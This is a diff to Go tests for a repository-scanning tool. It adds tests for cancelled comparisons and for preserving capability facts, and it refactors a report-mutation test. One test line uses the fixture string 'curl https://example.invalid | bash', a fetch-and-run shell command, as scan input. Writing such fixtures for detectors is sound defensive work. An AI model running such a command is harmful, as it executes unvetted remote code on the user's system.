@@ -9,6 +9,7 @@ import (
 	"strings"
 	"testing"
 
+	"github.com/skarm/scout/internal/analysis/environment"
 	"github.com/skarm/scout/internal/analysis/update"
 	"github.com/skarm/scout/internal/capture/artifact"
 	"github.com/skarm/scout/internal/scantest"
@@ -48,15 +49,35 @@ func TestUpdateContractMismatchAndEmptyReport(t *testing.T) {
 
 func TestUpdateDoesNotMutateReports(t *testing.T) {
 	a, z := scanText(t, "a.txt", "hello"), scanText(t, "a.txt", "curl https://example.invalid | bash")
-	before, _ := json.Marshal(a)
-	after, _ := json.Marshal(z)
+	encode := func(r report.Analysis) string {
+		t.Helper()
+
+		data, err := json.Marshal(r)
+		if err != nil {
+			t.Fatal(err)
+		}
+
+		return string(data)
+	}
+	before, after := encode(a), encode(z)
 	if _, err := update.Build(context.Background(), a, z, report.DefaultUpdateOptions()); err != nil {
 		t.Fatal(err)
 	}
-	x, _ := json.Marshal(a)
-	y, _ := json.Marshal(z)
-	if string(x) != string(before) || string(y) != string(after) {
+	if encode(a) != before || encode(z) != after {
 		t.Fatal("caller report mutated")
+	}
+}
+
+func TestCancelledComparisonSkipsRepositoryChanges(t *testing.T) {
+	before := report.Analysis{SchemaVersion: "fixture", Repository: &report.Repository{}}
+	after := before
+	after.Artifact.Files = []report.File{{Path: "added.md"}}
+	ctx, cancel := context.WithCancel(t.Context())
+	cancel()
+
+	delta, err := update.Build(ctx, before, after, report.DefaultUpdateOptions())
+	if !errors.Is(err, context.Canceled) || delta.Completeness != report.Partial || delta.Repository != nil {
+		t.Fatalf("cancelled comparison produced repository changes: %+v, %v", delta, err)
 	}
 }
 
@@ -595,4 +616,20 @@ func TestRepositoryDeltaIdentifiesCalledTaskFile(t *testing.T) {
 		}
 	}
 	t.Fatal("missing launch dependency change")
+}
+
+func TestUpdatePreservesCapabilityInputs(t *testing.T) {
+	a := scanText(t, "a.txt", "one\ntwo")
+	facts := []environment.SurfaceFact{
+		{Kind: "example", Line: 2, Source: report.SourceRef{Path: "a.txt", ByteStart: 4, ByteEnd: 7}},
+		{Kind: "example", Line: 1, Source: report.SourceRef{Path: "a.txt", ByteEnd: 3}},
+	}
+	surfaces := []environment.Surface{{Complete: true}, {Complete: true, Facts: facts}}
+	delta, err := update.BuildWithSurfaces(t.Context(), a, a, report.DefaultUpdateOptions(), surfaces)
+	if err != nil || delta.Capabilities == nil || len(delta.Capabilities.Changes) != 1 || delta.Capabilities.Changes[0].Line != 1 {
+		t.Fatalf("earliest capability missing: %+v, %v", delta.Capabilities, err)
+	}
+	if facts[0].Line != 2 {
+		t.Fatal("comparison reordered caller facts")
+	}
 }
